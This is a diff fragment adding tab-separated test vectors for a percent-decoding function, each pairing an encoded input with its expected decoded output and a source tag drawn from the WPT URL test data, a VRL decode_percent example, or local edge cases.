+%GH	%GH	wpt-url:urltestdata.json#822	same	
+%EF	�	wpt-url:urltestdata.json#823	same	
+file://a%C2%ADb/p	file://a­b/p	wpt-url:urltestdata.json#849	same	
+file://%C2%AD/p	file://­/p	wpt-url:urltestdata.json#854	same	
+non-special:cannot-be-a-base-url-!"$%&'()*+,-.;<=>@[\\]^_`{|}~@/	non-special:cannot-be-a-base-url-!"$%&'()*+,-.;<=>@[\\]^_`{|}~@/	wpt-url:urltestdata.json#860	same	
+foo:// !"$%&'()*+,-.;<=>@[\\]^_`{|}~@host/	foo:// !"$%&'()*+,-.;<=>@[\\]^_`{|}~@host/	wpt-url:urltestdata.json#864	same	
+wss:// !"$%&'()*+,-.;<=>@[]^_`{|}~@host/	wss:// !"$%&'()*+,-.;<=>@[]^_`{|}~@host/	wpt-url:urltestdata.json#865	same	
+foo://joe: !"$%&'()*+,-.:;<=>@[\\]^_`{|}~@host/	foo://joe: !"$%&'()*+,-.:;<=>@[\\]^_`{|}~@host/	wpt-url:urltestdata.json#866	same	
+wss://joe: !"$%&'()*+,-.:;<=>@[]^_`{|}~@host/	wss://joe: !"$%&'()*+,-.:;<=>@[]^_`{|}~@host/	wpt-url:urltestdata.json#867	same	
+foo://!"$%&'()*+,-.;=_`{}~/	foo://!"$%&'()*+,-.;=_`{}~/	wpt-url:urltestdata.json#868	same	
+wss://!"$&'()*+,-.;=_`{}~/	wss://!"$&'()*+,-.;=_`{}~/	wpt-url:urltestdata.json#869	same	
+foo://host/ !"$%&'()*+,-./:;<=>@[\\]^_`{|}~	foo://host/ !"$%&'()*+,-./:;<=>@[\\]^_`{|}~	wpt-url:urltestdata.json#870	same	
+wss://host/ !"$%&'()*+,-./:;<=>@[\\]^_`{|}~	wss://host/ !"$%&'()*+,-./:;<=>@[\\]^_`{|}~	wpt-url:urltestdata.json#871	same	
+ !"$%&'()*+,-./:;<=>	 !"$%&'()*+,-./:;<=>	wpt-url:urltestdata.json#872	same	
+$%&'()*+,-./:;<=>?@[\\]^_`{|}~	$%&'()*+,-./:;<=>?@[\\]^_`{|}~	wpt-url:urltestdata.json#874	same	
+https://a%C2%ADb/	https://a­b/	wpt-url:urltestdata.json#934	same	
+https://%C2%AD/	https://­/	wpt-url:urltestdata.json#936	same	
+foo%20%23%22%3C%3E%3F%60%7B%7D%2F%3A%3B%3D%40%5B%5C%5D%5E%7C%24%25%26%2B%2C%21%27%28%29%7Ebar	foo #"<>?`{}/:;=@[\\]^|$%&+,!'()~bar	vrl-0.35.0:decode_percent.rs:test decode	same	
+foo%20bar%3F	foo bar?	vrl-0.35.0:decode_percent.rs:example	same	
+%	%	edge	same	
+%4	%4	edge	same	
+%zz	%zz	edge	same	
+%+1	%+1	edge	same	
+%-1	%-1	edge	same	
+%FF	�	edge	same	
+%C3	�	edge	same	
+%C3%A9	é	edge	same	
+a+b	a+b	edge	same	
+%%41	%A	edge	same	
+%éx	%éx	edge	same	
+100%	100%	edge	same	
+%2B+%2b	+++	edge	same	
+%e2%82%ac	€	edge	same	
